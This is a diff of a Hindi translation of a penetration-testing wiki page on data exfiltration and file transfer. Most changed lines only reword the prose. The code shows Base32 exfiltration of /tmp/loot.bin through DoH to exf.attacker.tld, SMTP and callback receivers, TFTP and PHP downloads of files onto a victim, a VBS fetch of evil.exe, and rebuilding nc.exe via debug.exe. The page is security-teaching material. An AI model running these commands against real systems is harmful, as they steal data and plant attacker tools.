+यदि पारंपरिक UDP/53 DNS ट्रैफ़िक बहुत दिखाई देता है या ब्लॉक है, लेकिन बाहर जाने वाले HTTPS की व्यापक रूप से अनुमति है, तो सामान्य DNS-लेबल एक्सफ़िल्ट्रेशन पैटर्न को सार्वजनिक रिज़ॉल्वर को भेजे गए **DoH** अनुरोधों के भीतर लपेटा जा सकता है। प्रत्येक लेबल को 63-बाइट की DNS सीमा से काफ़ी नीचे रखें और Base32 जैसे DNS-सुरक्षित वर्णमाला का उपयोग करें।
 
 ```bash
 # Encode -> split into DNS-safe labels -> send via DoH
@@ -541,13 +553,13 @@ base32 -w0 /tmp/loot.bin | tr -d '=' | tr 'A-Z' 'a-z' | fold -w32 | \
   done
 ```
 
-`exf.attacker.tld` के authoritative DNS server पर, queries को numeric prefix के अनुसार क्रमबद्ध करें और Base32 stream को फिर से reconstruct करें। इससे transport, classic UDP/53 DNS के बजाय resolver तक HTTPS के भीतर रहता है।<sup>[[2]](#references)</sup>
+`exf.attacker.tld` के लिए आधिकारिक DNS सर्वर पर, क्वेरीज़ को संख्यात्मक उपसर्ग के अनुसार क्रमबद्ध करें और Base32 स्ट्रीम को फिर से बनाएँ। इससे ट्रांसपोर्ट क्लासिक UDP/53 DNS के बजाय रिज़ॉल्वर तक HTTPS के भीतर रहता है।<sup>[[2]](#references)</sup>
 
-पूर्ण bidirectional DNS tunnel tooling (`iodine`, `dnscat2` आदि) के लिए [tunneling पेज](tunneling-and-port-forwarding.md) देखें।
+पूर्ण द्विदिशीय DNS टनल टूलिंग (`iodine`, `dnscat2` आदि) के लिए, [टनलिंग पेज](tunneling-and-port-forwarding.md) देखें।
 
 ## **SMTP**
 
-यदि आप किसी SMTP server को data भेज सकते हैं, तो Python से data प्राप्त करने के लिए एक SMTP बना सकते हैं:
+अगर आप किसी SMTP सर्वर को डेटा भेज सकते हैं, तो Python का उपयोग करके डेटा प्राप्त करने के लिए एक SMTP सर्वर बना सकते हैं:
 
 ```bash
 sudo python -m smtpd -n -c DebuggingServer :25
@@ -555,14 +567,14 @@ sudo python -m smtpd -n -c DebuggingServer :25
 
 ### goshs
 
-[goshs](https://github.com/patrickhener/goshs) OOB एक्सफ़िल्ट्रेशन परिदृश्यों के दौरान ईमेल कॉलबैक पकड़ने के लिए तुरंत SMTP सर्वर शुरू कर सकता है।<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) OOB एक्सफ़िल्ट्रेशन परिदृश्यों के दौरान ईमेल कॉलबैक प्राप्त करने के लिए तुरंत एक SMTP सर्वर शुरू कर सकता है।<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMTP callback server
 goshs -smtp -smtp-domain [REDACTED]
 ```
 
-प्राप्त ईमेल और कॉलबैक सीधे टर्मिनल आउटपुट में प्रदर्शित होते हैं।
+प्राप्त ईमेल और कॉलबैक सीधे टर्मिनल आउटपुट में दिखाए जाते हैं।
 पूर्ण OOB कवरेज के लिए इसे DNS कॉलबैक सर्वर के साथ जोड़ा जा सकता है:
 
 ```bash
@@ -590,7 +602,7 @@ pip install ptftpd
 ptftpd -p 69 tap0 . # ptftp -p <PORT> <IFACE> <FOLDER>
 ```
 
-**victim** में, Kali सर्वर से कनेक्ट करें:
+**विक्टिम** पर, Kali सर्वर से कनेक्ट करें:
 
 ```bash
 tftp -i <KALI-IP> get nc.exe
@@ -598,7 +610,7 @@ tftp -i <KALI-IP> get nc.exe
 
 ## PHP
 
-PHP one-liner से फ़ाइल डाउनलोड करें:
+PHP की एक-लाइनर से फ़ाइल डाउनलोड करें:
 
 ```bash
 echo "<?php file_put_contents('nameOfFile', fopen('http://192.168.1.102/file', 'r')); ?>" > down2.php
@@ -646,7 +658,7 @@ cscript wget.vbs http://10.11.0.5/evil.exe evil.exe
 
 ## Debug.exe
 
-`debug.exe` प्रोग्राम न केवल बाइनरी का निरीक्षण करने की अनुमति देता है, बल्कि इसमें **हेक्स से उन्हें फिर से बनाने की क्षमता** भी है। इसका अर्थ है कि बाइनरी का हेक्स प्रदान करके, `debug.exe` बाइनरी फ़ाइल बना सकता है। हालांकि, यह ध्यान रखना महत्वपूर्ण है कि debug.exe की **64 kb तक के आकार वाली फ़ाइलों को असेंबल करने की सीमा** है।<sup>[[1]](#references)</sup>
+`debug.exe` प्रोग्राम न केवल बाइनरी का निरीक्षण करने देता है, बल्कि इसमें उन्हें हेक्स से फिर से बनाने की **क्षमता** भी है। इसका अर्थ है कि बाइनरी का हेक्स उपलब्ध कराने पर, `debug.exe` बाइनरी फ़ाइल बना सकता है। हालाँकि, यह ध्यान रखना महत्वपूर्ण है कि debug.exe की **64 kb तक की फ़ाइलें असेंबल करने की सीमा** है।<sup>[[1]](#references)</sup>
 
 ```bash
 # Reduce the size
@@ -654,24 +666,25 @@ upx -9 nc.exe
 wine exe2bat.exe nc.exe nc.txt
 ```
 
-फिर टेक्स्ट को windows-shell में कॉपी-पेस्ट करें और nc.exe नाम की एक फ़ाइल बन जाएगी।
+फिर टेक्स्ट को कॉपी करके Windows शेल में पेस्ट करें; इससे nc.exe नाम की फ़ाइल बन जाएगी।
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Windows में फ़ाइलें स्थानांतरित करना](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
-- [2] [Google Public DNS - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
+- [1] [Windows में फ़ाइलें ट्रांसफ़र करना](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
+- [2] [Google सार्वजनिक DNS - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
 - [3] [Rclone `crypt` बैकएंड](https://rclone.org/crypt/)
 - [4] [goshs](https://github.com/patrickhener/goshs)
 - [5] [C2 के रूप में Discord और पीछे छूटे कैश किए गए साक्ष्य](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
-- [6] [Discord Webhooks – Webhook निष्पादित करें](https://discord.com/developers/docs/resources/webhook#execute-webhook)
-- [7] [Discord Forensic Suite (कैश पार्सर)](https://github.com/jwdfir/discord_cache_parser)
-- [8] [प्रीसाइन किए गए URLs के साथ ऑब्जेक्ट अपलोड करना - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
-- [9] [QUIC-Exfil: डेटा एक्सफ़िल्ट्रेशन हमले करने के लिए QUIC की Server Preferred Address सुविधा का दोहन](https://arxiv.org/abs/2505.05292)
-- [10] [Put Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
-- [11] [Rclone दस्तावेज़](https://rclone.org/docs/#configuration-encryption)
-- [12] [RubyHack – RubyGems और RubyDoc की जांच](https://www.rubyhack.ai/)
-- [13] [JFrog Security Research – GemStuffer का विश्लेषण](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
+- [6] [Discord Webhooks – वेबहुक निष्पादित करें](https://discord.com/developers/docs/resources/webhook#execute-webhook)
+- [7] [Discord फोरेंसिक सुइट (कैश पार्सर)](https://github.com/jwdfir/discord_cache_parser)
+- [8] [प्रीसाइन्ड URL के साथ ऑब्जेक्ट अपलोड करना - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
+- [9] [QUIC-Exfil: डेटा निष्कासन हमले करने के लिए QUIC के सर्वर-पसंदीदा पता फ़ीचर का दोहन](https://arxiv.org/abs/2505.05292)
+- [10] [ब्लॉब डालें (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
+- [11] [Rclone दस्तावेज़ीकरण](https://rclone.org/docs/#configuration-encryption)
+- [12] [RubyHack – RubyGems और RubyDoc की जाँच](https://www.rubyhack.ai/)
+- [13] [JFrog सुरक्षा अनुसंधान – GemStuffer विश्लेषण](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
 - [14] [RubyGems.org API – gem और webhook विधियाँ](https://guides.rubygems.org/rubygems-org-api/)
-- [15] [Bitdefender – 3AM ने यूरोपीय स्कूलों पर हमला किया](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
-
-{{#include ../banners/hacktricks-training.md}}
+- [15] [Bitdefender – 3AM ने यूरोपीय स्कूलों को निशाना बनाया](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
+- [16] [Virus Bulletin - Gorbag: सीमा पर Orcs (श्वेतपत्र)](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
+- [17] [ESET अनुसंधान - Gorbag: यूक्रेन से खुफिया जानकारी जुटाते सीमा पर Orcs](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
+- [18] [Telegram बॉट API - sendDocument](https://core.telegram.org/bots/api#senddocument)
